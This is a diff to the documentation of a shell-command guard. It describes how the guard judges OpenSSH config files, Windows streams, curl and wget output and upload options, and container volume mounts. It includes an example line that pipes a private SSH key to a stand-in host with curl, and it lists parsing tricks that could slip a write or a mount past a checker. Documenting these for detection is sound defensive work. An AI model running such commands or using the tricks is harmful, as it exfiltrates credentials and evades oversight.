@@ -1127,7 +1127,19 @@ that one word.
 clone already uses the config it sets (`core.sshCommand`). A library
 OpenSSH is told to load (`ssh -I LIB`, the `PKCS11Provider` and
 `SecurityKeyProvider` settings) is native code the guard does not read:
-`unknown`, "loads a library into the program". PowerShell's `$env:NAME =
+`unknown`, "loads a library into the program".
+A configuration file given to OpenSSH's programs (`-F`, the last one given,
+and the file of an `Include` option) may set any of those commands: it is
+`unknown`, "takes options from a file the guard does not read", as curl's
+`-K` is, unless it is the null device or `none`, which read none. `sshfs`'s
+`-F` and `Include` are read the same way. The options before the command are
+read, and read again after the host, so a letter after the host that is the
+remote command's own option is that command's. The log the `-E` option appends
+to and the files the `UserKnownHostsFile` option names (which a host is added
+to) are written files, judged where they land. A setting only known when it
+runs may be an `Include` or a `UserKnownHostsFile`: the first is `unknown`,
+the second a write to a file only known when it runs, as a `-E` only known
+then is; one whose key is written out and is neither is neither. PowerShell's `$env:NAME =
 $null` removes the variable, and names no command.
 
 A value only known when it runs (`GIT_SSH_COMMAND="$cmd" git fetch`,
@@ -4449,8 +4461,14 @@ judged as it was. The cases are in `tests/cases/resolved_links.cases`.
 - `NUL` is the null device in any folder, and so are the other names Windows keeps for a device (`AUX`, `PRN`, `COM1`, `LPT1`...), `\\.\NUL` and PowerShell's `$null` value (see "Where a line is"); in PowerShell a bare `NUL` or `CON` is one only on the file system. In a POSIX shell `$null` is the variable `null`, only known when it runs; in cmd, and quoted in PowerShell, it is a file name. In a longer PowerShell word `$null` is the empty string: `$null\Windows` is `\Windows`, a folder at the top of the disk.
 - On POSIX `/dev/fd/<digits>` is a descriptor, but a path that goes on past `/dev/fd` with anything else is no device: on Linux `/dev/fd` is a link to `/proc/self/fd`, so `echo x > /dev/fd/../cwd/../stdout` writes the file `stdout` above the working folder. It is judged where its spelling lands and as a place only known when it runs, so it is `overwrite` (see [Core](core.md#what-core-judges)); `echo x > /dev/fd/1` and `> /dev/null` stay safe.
 - In PowerShell and cmd a name is read the way Windows reads it: `.git.`, `.git `
-  and `GIT~1` are the repository's history, and `x.txt:stream` is known only
-  when it runs (see [Core](core.md#what-core-judges)).
+  and `GIT~1` are the repository's history, and a stream of a file or of a
+  folder is judged where the path before the stream lands, unless a wildcard
+  comes before the colon (a pattern of a drive's name, known only when it
+  runs) (see [Core](core.md#what-core-judges)). A PowerShell word of a
+  variable, a colon and a name is one word to a native program, the
+  variable's value and the colon and the name, so it is a stream of the
+  folder the variable names; a `~` followed by a colon is the home directory
+  in a line of any shell, never another user's.
 - **A cmd argument that starts with `/` is a switch only by its shape**: a
   switch name (letters, digits, `-`, `+` and `?`: `/q`, `/-y`, `/?`, `/mir`),
   or a run of names of at most three characters each (`/s/q`), each with an
@@ -4598,10 +4616,23 @@ writes one is `overwrite` with the reason `writes to a file a tool runs on its
 own` (the verb of the line: `edits` for `sed -i`, `creates` for `touch`). The
 rule is the same as for every sensitive place: core's `place_into` answers it,
 so every writer the guard knows (a redirect, `tee`, `cp`, `mv`, `ln`,
-`install`, `rsync`, `sed -i`, `perl -i`, `dd`, `curl -o`, `certutil`, `sponge`,
+`install`, `rsync`, `sed -i`, `perl -i`, `dd`, `curl -o` (and the headers,
+cookies, trace, log and state files curl and wget write, and the files a
+`curl --write-out` format writes), `certutil`, `sponge`,
 `awk -i inplace`, `ex`, `vim`, `Set-Content`, `Out-File`, `Export-Csv`,
 `Copy-Item`, `copy`, `xcopy`, ...) finds it without a rule of its
 own.
+
+curl's and wget's long options are read by their own name, or by a start of
+it that no other option of the program shares: an option that is the start of
+another's name is its own option and not the longer one. A `--write-out`
+format only known when it runs, that holds an expansion (a variable, a
+command, one of curl's own variables, a substitution or a slice of a
+variable as cmd reads it, and in PowerShell an expression or a splat), may
+name any file for its output, and so may a value of one of curl's `--expand-`
+options that holds one of curl's own variables: each is a write to a file only
+known when it runs. A format read from a file holds what the guard does not
+read, as `-K` does.
 
 | Line | Verdict |
 | --- | --- |
@@ -5559,8 +5590,9 @@ reads and the other sends, and a line can be both: `cat ~/.ssh/id_ed25519 |
 curl -d @- https://x.example` is `read_secret` for the `cat`.
 
 A file a program takes its words or its options from is a file it reads:
-`xargs -a FILE` (`--arg-file`), curl's `-K` (`--config`), and wget's
-`--config` and `-i` (`--input-file`). curl's and wget's options can name a
+`xargs -a FILE` (`--arg-file`), curl's `-K` (`--config`) and a `--write-out`
+format given as a file, and wget's `--config` and `-i` (`--input-file`).
+curl's and wget's options can name a
 file to upload or to write and an address the line does not show, so such
 a file is `unknown` too, "takes options from a file the guard does not
 read" (`-K -` reads the input). git shows a file of the repository's history
@@ -5582,7 +5614,33 @@ writes them, bare or in double quotes, and no quoted or single-quoted one
 case; a literal `~` there names a folder of that name, and so does cmd's
 `%HOME%`, which stays as written where the machine has no such variable).
 curl's `--variable name@file` reads the file (`-` is the input), and sends it when an `--expand-…`
-option is given, which the guard does not follow into the text; a value
+option is given, which the guard does not follow into the text. The `--expand-`
+form of every option the guard reads is read as the option is, its value only
+known when it runs when it holds one of curl's own variables: one of the
+data, form, header and upload options that names a file to send is `unknown`,
+"sends a file only known when it runs", and `--expand-config` is `-K`. A value
+of `--expand-variable` that holds one is read where the line runs: a name that
+holds one may expand to any file, and a file named after it that holds one is
+a file only known when it runs, each read and sent like the file of
+`--variable` when an `--expand-` option puts it. The same holds for a file
+only known when the line runs that curl is given without an `--expand-`
+option: the name in a variable given to an option that reads a file for a
+body, a header, a form field or an upload, quoted or not, and a `--variable`
+value that is not all written out, is `unknown`, "sends a file only known when
+it runs". A word that is an option with a value attached to it, only known
+when the line runs, is read as the option and its value as two words, so any
+option of curl is read the same either way, and so is any option of wget, by
+the letters of wget that take a value. wget's long options are read by their
+whole name, or by a start of it that no other long option of wget shares, as
+getopt reads them, up to a `--`. The file wget's `--post-file` and
+`--body-file` post is `unknown`, "sends a file only known when it runs", when
+it is only known when the line runs, as the file curl uploads is. A value that
+starts with an expansion is data, not a file. A file written out beside an
+expansion is the file it names, a file in a folder only known when it runs is
+read by its name (a secret is one anywhere), one whose own name holds an
+expansion is only known when it runs, the parameter of a function is read
+where the function is called, and a variable of a `for` over words written out
+is read in the words each takes. A value
 (`name=text`) is no file. Each short option is read in a cluster of
 flags too (`curl -sK f`, `wget -qi f`, `xargs -0a f`). `split` and `csplit`
 read the file they cut into pieces, with their options read in clusters
@@ -7364,6 +7422,63 @@ again, so `rmi` and `image rm` of the images they name, forced or not, and a
 -aq)`) destroy. The global options of each program that take a value (`-H`,
 `--context`, `-n`) are skipped to find the command.
 
+A container that mounts a path of the machine (the volume and mount options
+of `docker`, `podman` and `nerdctl`, for `run`, `create`, `container run` and
+compose's `run`) runs a command on the files there that the line does not
+show. A source beyond the workspace, one only known when it runs, and one the
+folder the line is in does not hold is `unreadable`, "runs a command in a
+container that mounts" the place, as bubblewrap's binds are. The folder the
+line is in (as a variable, a command substitution or cmd's variable) is the
+workspace, alone or with a path written out after it, unless the line sets
+that variable, defines or aliases `pwd`, or the rest holds an expansion or a
+step up: a POSIX shell's variables and commands are in the case they are
+written in, PowerShell's and cmd's in any. A path in the workspace, a plainly
+named folder in a temporary one, a named volume and a mount of the container's
+own (an anonymous volume, a volume type, a memory file system) are not a mount
+of the machine; the temporary folder itself and what other programs keep in it
+(the sockets and folders of the display, terminal and agents, a name that
+starts with a dot) are. The options are read as pflag reads them, up to the
+image: a long option the guard does not know takes the next word, as does any
+option that takes a value, whatever the word looks like, a value attached with
+an equals sign is read as one given in the next word, and a word after the
+image is the container's command's own. A word before the image that is only
+known when it runs, and may be options, is a path only known when it runs. A
+word that is one option with an expansion in quotes in it is not several: it
+is read by the option's name and the value written with it, which is only
+known when the line runs (and a `--mount` value attached to its option goes
+through the same reading as one after a space), and the words after it are
+read on, so a volume option after it is still a mount. A word that starts as
+an option and is not read as one, where a letter of a cluster only known when
+it runs may be a volume option, is a path only known when it runs. `--mount`
+is read as docker reads it, as CSV with its names and type in any case, and a
+volume told to bind a device mounts it. In PowerShell an unquoted comma list
+is one word for a program, and so is a variable, a colon and more with no
+space between them.
+
+A `--mount` value only known when it runs is the workspace only when its one
+source is the folder the line is in and no other field holds an expansion: any
+field may add a source of its own, and docker takes the last, so an expansion
+in the target or in a flag's value leaves the mount a path only known when it
+runs, as does a second source. The shell's own quote around the whole value is
+not a CSV quote. The value is read from the word as it is written, and the
+shell takes a quote or an escape out before docker reads the CSV, so one in
+the value (of the shell's, or cmd's caret) may spell a field of its own, a
+second source: only one pair of double quotes around all of the source's own
+value is left, and in PowerShell and cmd the backslash of its path, not at its
+end. Any other leaves the mount a path only known when it runs. A source of a
+bind that holds a quote (a Windows backslash and a quote is one) is a path
+only known when it runs too.
+The options that take no value are those of docker, podman, nerdctl and
+compose that are flags (the run's cleanup and init flags, the TLS, proxy and
+registry flags and the like), with the global ones their commands accept after
+`run` (podman's, nerdctl's and docker's remote, debug, syslog, experimental and
+TLS flags); any other takes the next word, so one missed would make a later
+volume option its value.
+`--use-api-socket` mounts the Docker socket, `--rootfs` makes the word where
+the image stands the path of the container's root file system, a mount of it,
+and what may take a value or not (the pull, systemd and unpack options,
+compose's quiet build) is read both ways, a mount either finds being one.
+
 **Clusters.** `kubectl` and `oc`: `delete` of anything, with the reason naming
 a namespace, `--all` or `-A`; `drain`; `scale --replicas=0`; `replace --force`;
 `apply --prune`; `apply --force`, which deletes an object it cannot patch and
@@ -8072,7 +8187,11 @@ when it runs, is `Unknown`.
   partial clone (which any of them may make over the network). Each runs a
   program or touches the network from configuration the guard cannot see.
 - Package managers and build tools (`cargo`, `npm`, `pip`, `make`, `brew`,
-  `dotnet`, ...) are `Changes` whatever their subcommand.
+  `dotnet`, ...) are `Changes` whatever their subcommand. A subcommand of
+  `cargo`, `npm`, `pnpm`, `yarn`, `uv`, `pipx` or a runner of a project's
+  environment (`poetry`, `pdm`, `hatch`, `conda`, `pixi`, `pipenv`, `volta`)
+  only known when it runs is `Unknown`: it may be a command that runs a
+  program, or a program the tool finds by that name.
 - A program named with a folder is the program the shell finds by that name
   only in a system folder (`/bin`, `/usr/bin`, `/usr/local/bin`,
   `/opt/homebrew/bin`): `./cat`, `bin/ls` and `/tmp/x/ls` are `Unknown`, as are
